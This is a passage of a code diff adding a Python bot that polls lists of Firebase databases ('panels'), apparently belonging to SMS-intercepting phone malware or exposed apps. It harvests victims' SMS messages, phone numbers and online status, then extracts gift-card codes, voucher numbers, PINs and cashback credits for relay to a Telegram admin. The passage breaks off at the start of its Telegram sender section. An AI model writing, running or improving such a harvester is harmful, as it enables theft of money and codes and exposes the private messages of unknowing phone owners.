@@ -1,0 +1,1429 @@
+import os
+import re
+import sys
+import json
+import time
+import html
+import hashlib
+import threading
+from collections import deque
+from datetime import datetime, timezone, timedelta
+from concurrent.futures import ThreadPoolExecutor, as_completed
+
+import requests
+from requests.adapters import HTTPAdapter
+
+
+# ==============================================================================
+# 1. ENVIRONMENT, SINGLE-INSTANCE LOCK & HTTP CONNECTION POOLING
+# ==============================================================================
+BOT_TOKEN = os.environ.get("TELEGRAM_BOT_TOKEN", "").strip()
+ADMIN_CHAT_ID = str(os.environ.get("TELEGRAM_CHAT_ID", "")).strip()
+CLOUD_FB_URL = os.environ.get("CLOUD_FB_URL", "").strip().rstrip("/")
+IS_GITHUB = bool(os.environ.get("GITHUB_ACTIONS"))
+IS_RENDER = bool(os.environ.get("RENDER") or os.environ.get("RENDER_SERVICE_ID"))
+
+if not BOT_TOKEN:
+    raise RuntimeError("Missing TELEGRAM_BOT_TOKEN environment variable!")
+
+TG_API = f"https://api.telegram.org/bot{BOT_TOKEN}"
+IST = timezone(timedelta(hours=5, minutes=30))
+
+STATE_FILE = "catcher_state.json"
+DEFAULT_PANELS_FILE = "fb.txt"
+PID_LOCK_FILE = "universal_bot.pid"
+THREE_HOURS_SEC = 3 * 3600
+ONLINE_WINDOW_SEC = 300  # Strict 5-minute active window for true live device count
+
+HTTP = requests.Session()
+ADAPTER = HTTPAdapter(pool_connections=160, pool_maxsize=160, max_retries=0)
+HTTP.mount("https://", ADAPTER)
+HTTP.mount("http://", ADAPTER)
+
+STATE_LOCK = threading.RLock()
+ENGINE_RUNNING = False
+FIRST_SCAN_SEEDED = False
+
+CURRENT_ACTION = "Idle (Press Start Catcher)"
+LAST_CYCLE_SEC = 0.0
+SCAN_COUNT = 0
+LAST_CLOUD_SYNC = "Never"
+
+# Canonical device & cross-node phone maps
+KNOWN_DEVICES = {}          # (panel_idx, canon_dev_key) -> {"last_key": str, "phone": str, "real": bool, "online": bool}
+ID_TO_PHONE_CACHE = {}      # (panel_url, raw_dev_id) -> 10-digit phone
+PHONE_LOCATIONS = {}        # phone_or_devid -> set of (panel_url, bucket, raw_dev_id)
+
+SEEN_MSG_HASHES = deque(maxlen=120000)
+SEEN_MSG_HASH_SET = set()
+
+SEEN_REWARD_CODES = deque(maxlen=40000)
+SEEN_REWARD_CODE_SET = set()
+
+PANEL_SKIP_UNTIL = {}       # panel_url -> {"until": epoch_ts, "status": str, "fails": int}
+USER_INPUT_MODE = {}        # chat_id -> mode_name
+BLOCK_LOGS = deque(maxlen=60)
+BRAND_BURST_TRACKER = {}    # brand -> deque of timestamps (bomber spike guard)
+
+
+def acquire_single_instance_lock():
+    """Stops any lingering local/Pydroid/VPS duplicate process before starting."""
+    try:
+        if os.path.exists(PID_LOCK_FILE):
+            with open(PID_LOCK_FILE, "r", encoding="utf-8") as f:
+                old_pid = int((f.read() or "0").strip() or 0)
+            if old_pid and old_pid != os.getpid():
+                try:
+                    os.kill(old_pid, 9)
+                    time.sleep(0.5)
+                except Exception:
+                    pass
+        with open(PID_LOCK_FILE, "w", encoding="utf-8") as f:
+            f.write(str(os.getpid()))
+    except Exception:
+        pass
+
+
+# ==============================================================================
+# 2. DEFAULT VIP BRANDS, BLOCKED SENDERS, BUCKETS & STRICT REGEX RULES
+# ==============================================================================
+DEFAULT_VIP = [
+    "BGCITY", "BIGCTY", "GYFTR", "GYFTRR", "FLPKRT", "AMAZON", "AMZPAY",
+    "WOOHOO", "MYNTRA", "SWIGGY", "ZOMATO", "BKMSHW", "PAYTM", "PHONPE",
+    "TATNEU", "AJIO", "NYKAA", "DOMINO", "CRED", "MNTRA",
+    "BIGBKT", "BLINKT", "ZEPTO", "CROMAB"
+]
+
+DEFAULT_BLOCKED = [
+    "JIO", "JIOINF", "JIONET", "JIOCMD", "AIRTEL", "VI", "BSNL",
+    "HDFCBK", "ICICIB", "SBIINB", "AXISBK", "KOTAKB", "INDUS",
+    "YESBNK", "PNBSMS", "BOBTXN", "CANBNK", "UNIONB", "IDFCFB",
+    "AUBANK", "KOTAK", "AXIS", "TPNODL", "KISAAN", "ADHAAR",
+    "BESCOM", "MSEDCL", "SBICRD", "AMEXIN", "RBLBNK"
+]
+
+TARGET_BUCKETS = (
+    "messages", "clients", "devices", "users",
+    "All_Users", "All_User", "registeredDevices",
+    "Verify_Device", "user_data", "user_sms"
+)
+
+IGNORE_DEV_KEYS = {
+    "action", "actions", "webhookEvent", "sendSms", "commands",
+    "callForwarding", "notification", "broadcast", "stats",
+    "bot_catcher_state", "config", "admin", "settings", "metadata",
+    "fcm", "tokens", "_panelMeta", "saved_firebases", "tp_security"
+}
+
+NOISE_OR_STATUS_KW = (
+    "login otp", "is your otp", "otp is", "otp to register", "one time",
+    "use otp", "please use this otp", "login code", "verification code",
+    "verify your", "do not share", "never share", "reset your password",
+    "whatsapp code", "two-step", "2fa", "transaction otp", "debit", "debited",
+    "upi txn", "a/c", "account debited", "recharge now", "plan expired",
+    "delete your account", "valid for 3 mins", "valid for 5 minutes",
+    "received your", "has been received", "order #", "has been cancelled",
+    "refund initiated", "refund of rs", "payout amount", "floating cash",
+    "pickup order", "open box delivery", "share code", "deposited",
+    "payment of rs", "using apay balance", "thanks for registering",
+    "ipo request", "रिचार्ज", "पैक", "biometrics", "aadhaar", "pmkisan",
+    "under process", "will be delivered", "subscription has been activated",
+    "remaining balance", "ending with", "ec bill", "cons#",
+    "channel partner", "has been rejected", "refund the amount",
+    "daily free reward", "sign in now to", "8incom"
+)
+
+REWARD_STRONG_KW = (
+    "gift card", "gift voucher", "e-gift", "egift", "voucher code",
+    "reward code", "claim code", "promo code", "coupon code",
+    "site credit", "wallet credit", "cashback credited", "added to your wallet",
+    "supercoin", "gyftr", "bigcity", "golddropwins", "claim your reward",
+    "claim your cashback", "redeem your reward", "won a voucher", "won gift",
+    "voucher pin", "gift card number", "gift balance", "pay balance",
+    "google play recharge code"
+)
+
+LOG_REWARD_HINT_KW = (
+    "gift", "voucher", "reward", "code", "cashback", "credit",
+    "bigcity", "gyftr", "supercoin", "coupon", "claim", "redeem"
+)
+
+STRICT_DLT_RE = re.compile(r"^[A-Z]{2}-([A-Z]{4,9})-(S|T|G)$")
+BODY_SPOOF_RE = re.compile(
+    r"(?:^|\n|\|)\s*(?:sender|from|dlt|header|id)\s*[:=-]\s*(?:[A-Z]{2}-)?[A-Z0-9]{4,12}(?:-[STGP])?",
+    re.I
+)
+HIDDEN_CTRL_RE = re.compile(r"[\u200b-\u200f\u202a-\u202e\ufeff]")
+
+AMOUNT_RE = re.compile(r"(?:rs\.?|inr|₹)\s*([0-9]{1,6}(?:,[0-9]{2,3})*(?:\.[0-9]{1,2})?)", re.I)
+# Strictly requires BOTH uppercase letters AND digits in the same token (blocks pure words & pure order numbers)
+CODE_RE = re.compile(r"\b(?=[A-Z0-9-]{6,24}\b)(?=.*[A-Z])(?=.*[0-9])[A-Z0-9]+(?:-[A-Z0-9]+)*\b")
+CARD_NUM_RE = re.compile(r"(?:card\s*(?:no|number)|voucher\s*(?:no|number))\s*[:=-]?\s*([0-9]{12,19})", re.I)
+PIN_RE = re.compile(r"(?:pin|passcode)\s*[:=-]?\s*([0-9]{4,8})", re.I)
+URL_RE = re.compile(r"https?://[^\s<>\"']+", re.I)
+PHONE_RE = re.compile(r"(?:\+?91[\s-]?)?([6-9]\d{9})\b")
+
+
+# ==============================================================================
+# 3. STATE, RAM MONITOR, MODE PROFILES & CLOUD SYNC
+# ==============================================================================
+def get_ram_mb():
+    try:
+        if os.path.exists("/proc/self/status"):
+            with open("/proc/self/status", "r", encoding="utf-8", errors="ignore") as f:
+                for line in f:
+                    if line.startswith("VmRSS:"):
+                        kb = float(re.sub(r"\D", "", line) or 0)
+                        return kb / 1024.0
+    except Exception:
+        pass
+    try:
+        import resource
+        rss_kb = resource.getrusage(resource.RUSAGE_SELF).ru_maxrss
+        return (rss_kb / 1024.0) if sys.platform != "darwin" else (rss_kb / (1024.0 * 1024.0))
+    except Exception:
+        return 0.0
+
+
+def default_config():
+    default_mode = "RENDER" if IS_RENDER else "GITHUB"
+    return {
+        "cloud_url": CLOUD_FB_URL,
+        "run_mode": default_mode,
+        "panels": [],
+        "threads": 25 if default_mode == "RENDER" else 90,
+        "min_sms": 1,
+        "latest_window": 25,
+        "dead_block_sec": THREE_HOURS_SEC,
+        "min_val": 10.0,
+        "mid_val": 50.0,
+        "big_val": 250.0,
+        "sched_on": True,
+        "sched_start": 14,
+        "sched_end": 22,
+        "max_sms_age_sec": 300,
+        "bomber_burst_limit": 6,
+        "vip_senders": list(DEFAULT_VIP),
+        "blocked_senders": list(DEFAULT_BLOCKED),
+        "allow_samples": [],
+        "block_samples": [],
+        "live_watches": [],
+        "site_hits": {},
+        "stats": {
+            "caught": 0,
+            "priority_caught": 0,
+            "t1": 0,
+            "t2": 0,
+            "t3": 0,
+            "blocked": 0,
+            "skipped_low": 0,
+            "stale_skipped": 0,
+            "spoof_blocked": 0,
+            "dup_skipped": 0
+        }
+    }
+
+
+CONFIG = default_config()
+
+
+def ist_now():
+    return datetime.now(IST)
+
+
+def ist_str():
+    return ist_now().strftime("%I:%M:%S %p IST")
+
+
+def esc(val):
+    return html.escape(str(val or ""))
+
+
+def clean_invisible(text):
+    return HIDDEN_CTRL_RE.sub("", str(text or "")).strip()
+
+
+def remember_msg_hash(h):
+    if h in SEEN_MSG_HASH_SET:
+        return False
+    if len(SEEN_MSG_HASHES) == SEEN_MSG_HASHES.maxlen:
+        oldest = SEEN_MSG_HASHES.popleft()
+        SEEN_MSG_HASH_SET.discard(oldest)
+    SEEN_MSG_HASHES.append(h)
+    SEEN_MSG_HASH_SET.add(h)
+    return True
+
+
+def remember_reward_code(code_tok):
+    if code_tok in SEEN_REWARD_CODE_SET:
+        return False
+    if len(SEEN_REWARD_CODES) == SEEN_REWARD_CODES.maxlen:
+        oldest = SEEN_REWARD_CODES.popleft()
+        SEEN_REWARD_CODE_SET.discard(oldest)
+    SEEN_REWARD_CODES.append(code_tok)
+    SEEN_REWARD_CODE_SET.add(code_tok)
+    return True
+
+
+def normalize_fb_url(raw_url):
+    u = (raw_url or "").strip().rstrip("/")
+    if not u:
+        return ""
+    if not u.startswith("http"):
+        u = "https://" + u
+    if ".json" in u:
+        u = u.split(".json")[0]
+    return u.rstrip("/")
+
+
+def load_local_panels():
+    found = []
+    if os.path.exists(DEFAULT_PANELS_FILE):
+        try:
+            with open(DEFAULT_PANELS_FILE, "r", encoding="utf-8", errors="ignore") as f:
+                for line in f:
+                    for m in re.findall(r"https?://[a-zA-Z0-9._-]+firebaseio\.com", line):
+                        nu = normalize_fb_url(m)
+                        if nu and nu not in found:
+                            found.append(nu)
+        except Exception:
+            pass
+    return found
+
+
+def save_state():
+    global LAST_CLOUD_SYNC
+    with STATE_LOCK:
+        state_copy = dict(CONFIG)
+        raw_json = json.dumps(state_copy, ensure_ascii=False, indent=2)
+        try:
+            with open(STATE_FILE, "w", encoding="utf-8") as f:
+                f.write(raw_json)
+        except Exception:
+            pass
+
+        curl = normalize_fb_url(CONFIG.get("cloud_url") or CLOUD_FB_URL)
+        if curl:
+            try:
+                r = HTTP.put(f"{curl}/bot_catcher_state.json", data=raw_json.encode("utf-8"), timeout=8)
+                if r.status_code == 200:
+                    LAST_CLOUD_SYNC = ist_str()
+            except Exception:
+                pass
+
+
+def load_state():
+    global CONFIG
+    loaded = {}
+    if os.path.exists(STATE_FILE):
+        try:
+            with open(STATE_FILE, "r", encoding="utf-8") as f:
+                loaded = json.load(f)
+        except Exception:
+            loaded = {}
+
+    curl = normalize_fb_url(loaded.get("cloud_url") or CLOUD_FB_URL)
+    if curl:
+        try:
+            r = HTTP.get(f"{curl}/bot_catcher_state.json", timeout=8)
+            if r.status_code == 200 and isinstance(r.json(), dict):
+                loaded = r.json()
+        except Exception:
+            pass
+
+    base = default_config()
+    if isinstance(loaded, dict):
+        for k, v in loaded.items():
+            if k in base:
+                if k == "stats" and isinstance(v, dict):
+                    st = dict(base["stats"])
+                    st.update(v)
+                    base["stats"] = st
+                else:
+                    base[k] = v
+
+    if curl:
+        base["cloud_url"] = curl
+
+    local_p = load_local_panels()
+    merged = []
+    for p in (base.get("panels") or []) + local_p:
+        np = normalize_fb_url(p)
+        if np and np not in merged:
+            merged.append(np)
+    base["panels"] = merged
+
+    if not base.get("vip_senders"):
+        base["vip_senders"] = list(DEFAULT_VIP)
+    if not base.get("blocked_senders"):
+        base["blocked_senders"] = list(DEFAULT_BLOCKED)
+
+    CONFIG = base
+
+
+# ==============================================================================
+# 4. HARD DLT GATE FIRST, ANTI-SPOOF, BURST GUARD & PAYLOAD EXTRACTORS
+# ==============================================================================
+def hard_dlt_gate(raw_sender, body):
+    """Strict gate executed BEFORE any VIP brand or trained sample check."""
+    txt = clean_invisible(body)
+    if len(txt) < 12:
+        return False, "", "TooShort"
+
+    # 1. Anti-Body-Spoof check
+    if BODY_SPOOF_RE.search(txt):
+        return False, "", "BodySenderSpoof"
+    first_line = txt.splitlines()[0].strip() if txt.splitlines() else ""
+    if re.match(r"^\[?[A-Z]{2}-[A-Z]{4,9}-[STGP]\]?\s*[:|-]", first_line, re.I):
+        return False, "", "FakeHeaderPrefixSpoof"
+
+    # 2. Strict telecom DLT header check (no digits, '+', spaces, or '-P')
+    s = re.sub(r"\s+", "", clean_invisible(raw_sender)).upper()
+    if not s or "+" in s or any(ch.isdigit() for ch in s):
+        return False, "", "NonDLT_Number"
+    if s.endswith("-P"):
+        return False, "", "PromoHeader(-P)"
+
+    m = STRICT_DLT_RE.match(s)
+    if not m:
+        return False, "", "InvalidDLT_Format"
+
+    return True, m.group(1), "DLT_VERIFIED"
+
+
+def check_bomber_burst(brand, limit_per_min):
+    now_t = time.time()
+    dq = BRAND_BURST_TRACKER.setdefault(brand, deque(maxlen=30))
+    while dq and (now_t - dq[0]) > 60.0:
+        dq.popleft()
+    dq.append(now_t)
+    return len(dq) > limit_per_min
+
+
+def extract_amount(text):
+    best = None
+    for m in AMOUNT_RE.finditer(text or ""):
+        raw = m.group(1).replace(",", "").strip()
+        try:
+            v = float(raw)
+            if v > 0 and (best is None or v > best):
+                best = v
+        except Exception:
+            pass
+    return best
+
+
+def extract_codes_and_cards(text):
+    txt = clean_invisible(text)
+    codes = []
+    for m in CODE_RE.finditer(txt.upper()):
+        tok = m.group(0).strip()
+        if tok.startswith(("INR", "RS")) or tok in codes:
+            continue
+        codes.append(tok)
+
+    card_m = CARD_NUM_RE.search(txt)
+    pin_m = PIN_RE.search(txt)
+    items = codes[:4]
+    if card_m:
+        c_str = f"Card:{card_m.group(1)}" + (f" PIN:{pin_m.group(1)}" if pin_m else "")
+        if c_str not in items:
+            items.append(c_str)
+    return items
+
+
+def extract_links(text):
+    out = []
+    for u in URL_RE.findall(text or ""):
+        cu = u.rstrip(".,);]}>\"'")
+        if cu and cu not in out:
+            out.append(cu)
+    return out[:4]
+
+
+def normalize_sms_template(text):
+    t = clean_invisible(text).lower()
+    t = URL_RE.sub("<URL>", t)
+    t = AMOUNT_RE.sub("<AMT>", t)
+    t = CARD_NUM_RE.sub("card:<CARD>", t)
+    t = PIN_RE.sub("pin:<PIN>", t)
+    t = CODE_RE.sub("<CODE>", t)
+    t = re.sub(r"\b\d{4,}\b", "<NUM>", t)
+    t = re.sub(r"\s+", " ", t).strip()
+    return t
+
+
+def matches_trained_sample(body, sample):
+    if not body or not sample:
+        return False
+    nb = normalize_sms_template(body)
+    ns = normalize_sms_template(sample)
+    if len(ns) >= 12 and ns == nb:
+        return True
+    s_toks = re.findall(r"[a-z<>]{3,}", ns)
+    b_toks = set(re.findall(r"[a-z<>]{3,}", nb))
+    if len(s_toks) < 3:
+        sp = clean_invisible(sample).lower()
+        return len(sp) >= 10 and sp in clean_invisible(body).lower()
+    return (sum(1 for w in s_toks if w in b_toks) / float(len(s_toks))) >= 0.72
+
+
+def parse_sms_timestamp(msg_obj):
+    if not isinstance(msg_obj, dict):
+        return None, f"Caught {ist_str()}"
+    raw_ts = None
+    for fld in (
+        "timestamp", "time", "date", "received_at", "created_at",
+        "sent_at", "sms_time", "dt", "ts", "time_stamp", "date_time"
+    ):
+        val = msg_obj.get(fld)
+        if val not in (None, "", 0, False):
+            raw_ts = val
+            break
+    if raw_ts is None:
+        return None, f"Caught {ist_str()}"
+
+    now_ep = time.time()
+    parsed_ep = None
+    ts_s = str(raw_ts).strip()
+    if re.fullmatch(r"\d{10,13}", ts_s):
+        num = int(ts_s)
+        parsed_ep = (num / 1000.0) if num > 10**11 else float(num)
+    else:
+        fmts = (
+            "%Y-%m-%d %H:%M:%S", "%d-%m-%Y %H:%M:%S", "%d/%m/%Y %H:%M:%S",
+            "%Y-%m-%dT%H:%M:%S", "%Y-%m-%dT%H:%M:%SZ",
+            "%d-%m-%Y %I:%M:%S %p", "%d/%m/%Y %I:%M:%S %p",
+            "%Y-%m-%d %I:%M:%S %p", "%b %d, %Y %I:%M:%S %p", "%d %b %Y %H:%M:%S"
+        )
+        for fmt in fmts:
+            try:
+                parsed_ep = datetime.strptime(ts_s[:26].strip(), fmt).replace(tzinfo=IST).timestamp()
+                break
+            except Exception:
+                continue
+
+    if parsed_ep and 1700000000 < parsed_ep < (now_ep + 300):
+        age = max(0, int(now_ep - parsed_ep))
+        if age < 60:
+            age_lbl = f"{age}s ago"
+        elif age < 3600:
+            age_lbl = f"{age // 60}m {age % 60}s ago"
+        else:
+            age_lbl = f"{age // 3600}h {(age % 3600) // 60}m ago"
+        clock_str = datetime.fromtimestamp(parsed_ep, IST).strftime("%I:%M:%S %p IST")
+        return age, f"{clock_str} ({age_lbl})"
+
+    return None, f"{ts_s[:22]} | Caught {ist_now().strftime('%I:%M:%S %p')}"
+
+
+def add_block_log(sender, reason, body):
+    with STATE_LOCK:
+        st = CONFIG.setdefault("stats", {})
+        st["blocked"] = st.get("blocked", 0) + 1
+        if "Spoof" in reason:
+            st["spoof_blocked"] = st.get("spoof_blocked", 0) + 1
+        BLOCK_LOGS.append({
+            "time": ist_now().strftime("%H:%M:%S"),
+            "sender": clean_invisible(sender or "UNKNOWN")[:24],
+            "reason": reason[:40],
+            "body": re.sub(r"\s+", " ", clean_invisible(body))[:160]
+        })
+
+
+def classify_brand_sms(raw_sender, body):
+    # STEP 1: Hard DLT Gate First (no non-DLT number or spoof can ever bypass)
+    ok_dlt, brand, gate_reason = hard_dlt_gate(raw_sender, body)
+    if not ok_dlt:
+        return "BLOCK", 0, False, None, [], [], gate_reason
+
+    txt = clean_invisible(body)
+    low = txt.lower()
+
+    with STATE_LOCK:
+        vip_set = set(str(x).upper() for x in CONFIG.get("vip_senders", []))
+        blk_set = set(str(x).upper() for x in CONFIG.get("blocked_senders", []))
+        allow_samples = list(CONFIG.get("allow_samples", []))
+        block_samples = list(CONFIG.get("block_samples", []))
+        min_val = float(CONFIG.get("min_val", 10.0))
+        mid_val = float(CONFIG.get("mid_val", 50.0))
+        big_val = float(CONFIG.get("big_val", 250.0))
+        burst_lim = int(CONFIG.get("bomber_burst_limit", 6))
+
+    trained_allow = any(matches_trained_sample(txt, s) for s in allow_samples)
+
+    if not trained_allow:
+        if brand in blk_set:
+            return "BLOCK", 0, False, None, [], [], f"BlockedBrand:{brand}"
+        if any(matches_trained_sample(txt, b_pat) for b_pat in block_samples):
+            return "BLOCK", 0, False, None, [], [], "TrainedBlockSample"
+        if any(n_kw in low for n_kw in NOISE_OR_STATUS_KW):
+            return "BLOCK", 0, False, None, [], [], "OTP/Status/BillNoise"
+
+    amt = extract_amount(txt)
+    payloads = extract_codes_and_cards(txt)
+    links = extract_links(txt)
+
+    if amt is not None and amt < min_val and not trained_allow:
+        with STATE_LOCK:
+            CONFIG["stats"]["skipped_low"] = CONFIG["stats"].get("skipped_low", 0) + 1
+        return "SKIP_LOW", 0, False, amt, payloads, links, f"LowVal(<₹{min_val:g})"
+
+    has_strong_kw = any(kw in low for kw in REWARD_STRONG_KW)
+    has_payload = bool(payloads)
+
+    if not (trained_allow or (has_payload and (brand in vip_set or has_strong_kw))):
+        return "BLOCK", 0, False, amt, payloads, links, "NoCodeOrReward"
+
+    # Bomber burst guard for DLT flood spikes
+    if not trained_allow and check_bomber_burst(brand, burst_lim):
+        return "BLOCK", 0, False, amt, payloads, links, f"BomberBurstGuard:{brand}"
+
+    if trained_allow:
+        tier = 0
+        cat = "PRIORITY_TRAINED_SAMPLE"
+    elif amt is not None and amt >= big_val:
+        tier = 1
+        cat = f"DLT:{brand}"
+    elif amt is not None and amt >= mid_val:
+        tier = 2
+        cat = f"DLT:{brand}"
+    else:
+        tier = 3
+        cat = f"DLT:{brand}"
+
+    return "CAUGHT", tier, trained_allow, amt, payloads, links, cat
+
+
+# ==============================================================================
+# 5. MULTI-NODE FIREBASE SCANNER, CROSS-NODE PHONE MAP & 2.5s FAST-LANE WATCH
+# ==============================================================================
+def to_epoch(val):
+    if val in (None, "", False):
+        return None
+    s = str(val).strip()
+    if re.fullmatch(r"\d{10,13}", s):
+        num = int(s)
+        return (num / 1000.0) if num > 10**11 else float(num)
+    return None
+
+
+def get_sms_entries(dev_obj, latest_win):
+    if not isinstance(dev_obj, dict):
+        return []
+    for sub_k in ("sms", "messages", "inbox", "sms_list", "logs", "received_sms"):
+        sub = dev_obj.get(sub_k)
+        if isinstance(sub, dict) and sub:
+            return list(sub.items())[-latest_win:]
+    vals = [v for v in list(dev_obj.values())[-5:] if isinstance(v, dict)]
+    if vals and any(any(f in d for f in ("body", "message", "msg", "text", "smsBody", "content")) for d in vals):
+        return list(dev_obj.items())[-latest_win:]
+    return []
+
+
+def extract_phone_from_node(dev_id, dev_obj, sms_entries):
+    m = PHONE_RE.search(str(dev_id or ""))
+    if m:
+        return m.group(1)
+    if isinstance(dev_obj, dict):
+        for k, v in dev_obj.items():
+            kl = str(k)
+            if kl in IGNORE_DEV_KEYS or kl.lower() in ("sms", "messages", "inbox", "sms_list", "logs"):
+                continue
+            if isinstance(v, (str, int, float)):
+                m2 = PHONE_RE.search(str(v))
+                if m2:
+                    return m2.group(1)
+            elif isinstance(v, dict):
+                for nk, nv in v.items():
+                    if str(nk) in IGNORE_DEV_KEYS:
+                        continue
+                    if isinstance(nv, (str, int, float)):
+                        m3 = PHONE_RE.search(str(nv))
+                        if m3:
+                            return m3.group(1)
+    for _, msg in sms_entries[-5:]:
+        if isinstance(msg, dict):
+            for sk in ("to", "simNumber", "sim1", "phone", "recipient", "deviceNumber", "address_to", "msisdn"):
+                m4 = PHONE_RE.search(str(msg.get(sk) or ""))
+                if m4:
+                    return m4.group(1)
+    return ""
+
+
+def is_strictly_online(dev_obj, sms_entries):
+    if not isinstance(dev_obj, dict):
+        return False
+    for k in ("online", "isOnline", "status", "state"):
+        v = dev_obj.get(k)
+        if isinstance(v, bool) and v:
+            return True
+        if isinstance(v, str) and v.strip().lower() in ("online", "true", "connected"):
+            return True
+    now_t = time.time()
+    for tk in ("lastSeen", "last_seen", "updatedAt"):
+        ep = to_epoch(dev_obj.get(tk))
+        if ep and (now_t - ep) <= ONLINE_WINDOW_SEC:
+            return True
+    for _, msg in sms_entries[-2:]:
+        if isinstance(msg, dict):
+            for mtk in ("timestamp", "time", "received_at", "ts"):
+                mep = to_epoch(msg.get(mtk))
+                if mep and (now_t - mep) <= ONLINE_WINDOW_SEC:
+                    return True
+    return False
+
+
+def register_phone_location(key_str, panel_url, bucket, raw_dev_id):
+    if not key_str:
+        return
+    with STATE_LOCK:
+        locs = PHONE_LOCATIONS.setdefault(str(key_str), set())
+        if len(locs) < 8:
+            locs.add((panel_url, bucket, str(raw_dev_id)))
+
+
+def _process_device_record(p_idx, base_url, bucket, dev_id, dev_obj, resolved_phone, min_sms, latest_win, watches):
+    sms_list = get_sms_entries(dev_obj, latest_win)
+    if not sms_list and bucket != "messages":
+        return [], []
+
+    phone_10 = resolved_phone or extract_phone_from_node(dev_id, dev_obj, sms_list)
+    is_real_num = bool(phone_10)
+    canon_dev_key = phone_10 if phone_10 else str(dev_id)
+    display_phone = f"{phone_10} (ID:{str(dev_id)[:8]})" if (phone_10 and phone_10 != str(dev_id)) else (phone_10 or f"ID:{str(dev_id)[:12]}")
+
+    if phone_10:
+        register_phone_location(phone_10, base_url, bucket, dev_id)
+    register_phone_location(str(dev_id), base_url, bucket, dev_id)
+
+    is_on = is_strictly_online(dev_obj, sms_list)
+    wm_key = (p_idx, canon_dev_key)
+    prev_info = KNOWN_DEVICES.get(wm_key)
+    prev_last = prev_info["last_key"] if prev_info else None
+    newest_key = str(sms_list[-1][0]) if sms_list else str(dev_id)
+
+    KNOWN_DEVICES[wm_key] = {
+        "last_key": newest_key,
+        "phone": display_phone,
+        "real": is_real_num,
+        "online": is_on or (prev_info.get("online", False) if prev_info else False)
+    }
+
+    if len(sms_list) < min_sms:
+        return [], []
+
+    if not FIRST_SCAN_SEEDED:
+        for _, mv in sms_list:
+            if isinstance(mv, dict):
+                snd = mv.get("sender") or mv.get("address") or ""
+                bdy = mv.get("body") or mv.get("message") or mv.get("msg") or mv.get("text") or ""
+                if bdy:
+                    digest = hashlib.sha1(f"{snd}|{canon_dev_key}|{bdy}".encode("utf-8", errors="ignore")).hexdigest()
+                    remember_msg_hash(digest)
+                    for p_tok in extract_codes_and_cards(bdy):
+                        remember_reward_code(p_tok)
+        return [], []
+
+    if prev_last is not None and prev_last == newest_key:
+        return [], []
+
+    with STATE_LOCK:
+        max_age_sec = int(CONFIG.get("max_sms_age_sec", 300))
+
+    hits = []
+    watch_hits = []
+
+    for _, m in sms_list:
+        if not isinstance(m, dict):
+            continue
+        # Strictly read telecom header fields only (never title/body fallback)
+        sender = m.get("sender") or m.get("address") or ""
+        body = m.get("body") or m.get("message") or m.get("msg") or m.get("text") or ""
+        if not body:
+            continue
+
+        msg_hash = hashlib.sha1(f"{sender}|{canon_dev_key}|{body}".encode("utf-8", errors="ignore")).hexdigest()
+        if not remember_msg_hash(msg_hash):
+            continue
+
+        if watches:
+            haystack = f"{sender} {display_phone} {canon_dev_key} {body}".lower()
+            for w_item in watches:
+                if str(w_item).lower() in haystack:
+                    watch_hits.append((w_item, sender, display_phone, base_url, body))
+                    break
+
+        verdict, tier, is_prio, amt, payloads, links, reason = classify_brand_sms(sender, body)
+        if verdict == "BLOCK":
+            low_b = str(body).lower()
+            if any(h in low_b for h in LOG_REWARD_HINT_KW) or "Spoof" in reason:
+                add_block_log(sender or "NUM", reason, body)
+        elif verdict == "CAUGHT":
+            age_sec, sms_time_lbl = parse_sms_timestamp(m)
+            if age_sec is not None and age_sec > max_age_sec:
+                with STATE_LOCK:
+                    CONFIG["stats"]["stale_skipped"] = CONFIG["stats"].get("stale_skipped", 0) + 1
+                continue
+
+            fresh_payloads = [p for p in payloads if remember_reward_code(p)]
+            if not fresh_payloads and not is_prio:
+                with STATE_LOCK:
+                    CONFIG["stats"]["dup_skipped"] = CONFIG["stats"].get("dup_skipped", 0) + 1
+                continue
+
+            hits.append((tier, is_prio, sender, display_phone, base_url, amt, fresh_payloads or payloads, links, body, sms_time_lbl, reason))
+
+    return hits, watch_hits
+
+
+def scan_single_panel(p_idx, base_url, min_sms, latest_win, watches):
+    now_t = time.time()
+    skip_info = PANEL_SKIP_UNTIL.get(base_url)
+    if skip_info and now_t < skip_info.get("until", 0):
+        return skip_info.get("status", "DEAD"), [], []
+
+    with STATE_LOCK:
+        block_dur = int(CONFIG.get("dead_block_sec", THREE_HOURS_SEC))
+
+    all_hits = []
+    all_watches = []
+    found_active = False
+    got_4xx = False
+
+    try:
+        r1 = HTTP.get(f"{base_url}/.json?shallow=true", timeout=4.0)
+        if r1.status_code in (401, 403, 404, 423):
+            got_4xx = True
+        elif r1.status_code == 200 and isinstance(r1.json(), dict) and r1.json():
+            root_keys = set(r1.json().keys())
+            buckets = [b for b in TARGET_BUCKETS if b in root_keys] or [""]
+
+            bucket_maps = {}
+            for b in buckets:
+                path = f"/{b}.json" if b else "/.json"
+                r2 = HTTP.get(base_url + path, timeout=6.5)
+                if r2.status_code in (401, 403, 404, 423):
+                    got_4xx = True
+                    continue
+                if r2.status_code != 200 or not isinstance(r2.json(), dict):
+                    continue
+                nmap = r2.json()
+                bucket_maps[b] = nmap
+                # Pass 1: Cross-node phone discovery
+                for dev_id, dev_obj in nmap.items():
+                    if str(dev_id) in IGNORE_DEV_KEYS or not isinstance(dev_obj, dict):
+                        continue
+                    sms_list = get_sms_entries(dev_obj, latest_win)
+                    ph = extract_phone_from_node(dev_id, dev_obj, sms_list)
+                    if ph:
+                        ID_TO_PHONE_CACHE[(base_url, str(dev_id))] = ph
+
+            # Pass 2: Process messages with resolved real phone numbers
+            for b, nmap in bucket_maps.items():
+                for dev_id, dev_obj in nmap.items():
+                    if str(dev_id) in IGNORE_DEV_KEYS or not isinstance(dev_obj, dict):
+                        continue
+                    found_active = True
+                    resolved_ph = ID_TO_PHONE_CACHE.get((base_url, str(dev_id)), "")
+                    h, wh = _process_device_record(
+                        p_idx, base_url, b or "root", dev_id, dev_obj, resolved_ph, min_sms, latest_win, watches
+                    )
+                    all_hits.extend(h)
+                    all_watches.extend(wh)
+    except Exception:
+        pass
+
+    if found_active:
+        PANEL_SKIP_UNTIL.pop(base_url, None)
+        return "ACTIVE", all_hits, all_watches
+
+    status_lbl = "DEAD" if got_4xx else "EMPTY"
+    PANEL_SKIP_UNTIL[base_url] = {
+        "until": now_t + block_dur,
+        "status": status_lbl,
+        "fails": (skip_info.get("fails", 0) if skip_info else 0) + 1
+    }
+    return status_lbl, [], []
+
+
+# ==============================================================================
+# 6. PRIORITY TELEGRAM SENDER, FAST-LANE WATCH WORKER & ALL 10 BUTTONS
+# ==============================================================================
+LAST_TG_SEND_TS = 0.0
